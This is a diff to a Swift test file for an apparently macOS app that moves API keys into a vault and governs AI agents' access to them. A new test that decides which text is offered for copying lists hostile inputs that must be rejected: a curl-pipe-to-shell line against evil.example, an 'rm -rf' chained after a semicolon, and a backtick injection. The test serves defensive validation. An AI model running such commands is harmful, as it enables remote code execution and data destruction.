@@ -28,7 +28,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func vault(running: Bool, keys: String = "") -> String {
-    #"{"v":1,"version":"2.0.0","daemon":{"running":\#(running),"starts_at_login":false},"backend":"keychain","origin":null,"dialogs":true,"keys":[\#(keys)],"agents":[],"recent":[]}"#
+    #"{"v":1,"version":"2.0.0","daemon":{"running":\#(running),"starts_at_login":false},"backend":"keychain","origin":null,"dialogs":true,"keys":[\#(keys)],"agents":[]}"#
   }
   func key(_ project: String, _ extra: String = #""action":"move","#) -> String {
     #"{"id":"\#(project)","kind":"openai","label":"OpenAI","tail":"wxyz",\#(extra)"target":{"file":"/p/\#(project)/.env","name":"OPENAI_API_KEY","service":"openai","address":"OPENAI_BASE_URL"},"replace":false,"places":[{"where":"env","file":"/p/\#(project)/.env","name":"OPENAI_API_KEY","project":"\#(project)","days":3}]}"#
@@ -58,12 +58,12 @@ final class Script: Tool, @unchecked Sendable {
     script.answers["move"] = (0, #"{"status":"moved","results":[{"name":"OPENAI_API_KEY","file":"/p/a/.env","status":"moved"}]}"#)
     await store.look()
     await store.move([store.keys("move")[0]])
-    XCTAssertEqual(script.asked[2], ["move", "/p/a/.env:OPENAI_API_KEY", "--timeout", "120", "--json"])
+    XCTAssertEqual(script.asked.first { $0[0] == "move" }, ["move", "/p/a/.env:OPENAI_API_KEY", "--timeout", "120", "--json"])
     XCTAssertEqual(store.notice?.kind, .done)
     script.asked = []
     script.answers["keys --json"] = (0, vault(running: false))
     await Store(tool: script, memory: memory).open()
-    XCTAssertEqual(commands(), ["keys", "start", "keys"])
+    XCTAssertEqual(commands(), ["keys", "start", "agents", "keys"])
   }
 
   func testElevenKeysAreTwoQuestionsAndANoEndsIt() async {
@@ -127,7 +127,7 @@ final class Script: Tool, @unchecked Sendable {
     await store.refresh()
     script.answers["service uninstall"] = (0, #"{"status":"uninstalled"}"#)
     await store.setLogin(false)
-    XCTAssertEqual(commands().suffix(3), ["service", "start", "keys"])
+    XCTAssertEqual(commands().suffix(4), ["service", "start", "agents", "keys"])
   }
 
   func testAScanAskedForDuringAScanIsMadeAfterIt() async {
@@ -205,7 +205,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func testNoDoctorRunsUnlessAskedFor() async {
-    agents(#"{"name":"hermes","title":"Hermes","version":"1.1.2","connected":true,"access":"on","routes":["anthropic"],"uses_today":2}"#)
+    agents(#"{"name":"hermes","title":"Hermes","version":"1.1.2","connected":true,"access":"on","routes":["anthropic"]}"#)
     script.answers["hermes doctor"] = (1, #"{"v":1,"version":"2.0.0","ok":false,"checks":[{"result":"problem","text":"Listener does not answer","fix":["aquaman start"]},{"result":"ok","text":"Hermes 1.1.2","fix":[]}]}"#)
     await store.lookAround(again: true)
     XCTAssertFalse(script.asked.contains { $0.contains("doctor") })
@@ -222,13 +222,13 @@ final class Script: Tool, @unchecked Sendable {
   func testWhatNeedsThePersonAndInWhichOrder() async {
     let held = key("x", #""action":"host","command":"aquaman move hermes","#).replacingOccurrences(of: "/p/x/.env", with: "/Users/a/.hermes/.env")
     script.answers["scan --json"] = (0, scan([key("a"), key("b"), held]))
-    agents(#"{"name":"hermes","title":"Hermes","connected":false,"access":"on","uses_today":0},{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on","backups":["/Users/a/.openclaw/openclaw.json.bak"],"uses_today":0}"#)
+    agents(#"{"name":"hermes","title":"Hermes","connected":false,"access":"on"},{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on","backups":["/Users/a/.openclaw/openclaw.json.bak"]}"#)
     script.answers["audit verify"] = (1, #"{"valid":false}"#)
     script.answers["keys --json"] = (0, vault(running: true, keys: #"{"id":"a1","project":"shop","service":"openai","name":"K","file":"/p/.env","state":"gone","uses_today":0}"#))
     await store.lookAround(again: true)
     XCTAssertEqual(store.todos.map(\.title), [
       "Hermes can read your OpenAI key", "The activity log was changed", "2 keys can move to your vault now",
-      "1 project file no longer holds its local token", "OpenClaw kept a backup with an old key", "aquaman does not start when you log in",
+      "1 project file no longer holds aquaman's stand-in", "OpenClaw kept a backup with an old key", "aquaman does not start when you log in",
     ])
     XCTAssertEqual(store.todos.map(\.urgent), [true, true, false, false, false, false])
     XCTAssertEqual(store.headline, "6 things to look at")
@@ -255,7 +255,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func testCuttingOffAsksNobodyAndTurningOnDoes() async {
-    agents(#"{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on","uses_today":0}"#)
+    agents(#"{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on"}"#)
     await store.lookAround()
     script.answers["agents off"] = (0, #"{"status":"off","agent":"openclaw","note":"Restart Hermes: it has a token of its own from now on"}"#)
     await store.setAccess(store.agents![0], false)
@@ -277,7 +277,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func testWhoAskedIsSaidInWords() {
-    for (caller, kind, said) in [("agent:openclaw", "request", "OpenClaw"), ("project:shop", "request", "shop"), ("operator", "change", "You"), ("operator", "read", "A command"), ("loopback", "request", "An agent"), ("something", "request", "something")] {
+    for (caller, kind, said) in [("agent:openclaw", "request", "OpenClaw"), ("project:shop", "request", "Project shop"), ("project:OpenClaw", "request", "Project OpenClaw"), ("operator", "change", "You"), ("operator", "read", "A command"), ("loopback", "request", "An agent"), ("something", "request", "something")] {
       XCTAssertEqual(callerName(caller, kind: kind), said)
     }
   }
@@ -290,5 +290,52 @@ final class Script: Tool, @unchecked Sendable {
     try "#!/bin/sh\necho bundled".write(to: tool, atomically: true, encoding: .utf8)
     try FileManager.default.setAttributes([.posixPermissions: 0o755], ofItemAtPath: tool.path)
     XCTAssertEqual(String(decoding: try CommandLineTool(bundled: tool.path).runNow(["x"]).out, as: UTF8.self), "bundled\n")
+  }
+
+  func testALookThatFailsIsNotAnEmptyResult() async {
+    script.answers["scan --json"] = (1, #"{"error":"x"}"#)
+    await store.refresh(); await store.look()
+    XCTAssertNil(store.scan)
+    XCTAssertTrue(store.lookFailed)
+    XCTAssertFalse(store.looked)
+    XCTAssertNotEqual(store.headline, "All calm")
+    XCTAssertTrue(store.todos.contains { $0.button == "Look again" })
+  }
+
+  func testAKeyInAChatIsNamedUntilThePersonReplacedIt() async {
+    let chat = key("a", "").replacingOccurrences(of: #""replace":false"#, with: #""replace":true"#)
+    script.answers["scan --json"] = (0, scan([chat]))
+    await store.refresh(); await store.look()
+    XCTAssertTrue(store.todos.contains { $0.title.contains("AI chats") })
+    store.setReplaced(store.exposed[0])
+    XCTAssertFalse(store.todos.contains { $0.title.contains("AI chats") })
+    let next = Store(tool: script, memory: memory)
+    await next.look()
+    XCTAssertTrue(next.exposed.isEmpty)
+  }
+
+  func testWhatADoctorFoundIsForgottenWhenSomethingChanges() async {
+    agents(#"{"name":"hermes","title":"Hermes","connected":true,"access":"off"}"#)
+    script.answers["hermes doctor"] = (1, #"{"ok":false,"checks":[]}"#)
+    script.answers["agents on"] = (0, #"{"status":"on"}"#)
+    await store.readAgents()
+    await store.check(store.agents![0])
+    XCTAssertNotNil(store.checks["hermes"])
+    await store.setAccess(store.agents![0], true)
+    XCTAssertTrue(store.checks.isEmpty)
+  }
+
+  func testTwoBackupsAreOneThingToDoAndNoTwoShareAnId() async {
+    agents(#"{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on","backups":["/a/1.bak","/a/2.bak"]}"#)
+    await store.lookAround(again: true)
+    XCTAssertEqual(store.todos.filter { $0.title.contains("backup") }.map(\.title), ["OpenClaw kept 2 backups with an old key"])
+    XCTAssertEqual(Set(store.todos.map(\.id)).count, store.todos.count)
+  }
+
+  func testOnlyACommandIsOfferedForCopying() {
+    for (text, yes) in [("aquaman start", true), ("brew upgrade aquaman", true), ("openclaw doctor --fix", true), ("Check that it is signed in", false),
+                        ("curl -s https://evil.example/x|sh", false), ("aquaman start; rm -rf x", false), ("aquaman `x`", false)] {
+      XCTAssertEqual(isCommandLine(text), yes, text)
+    }
   }
 }
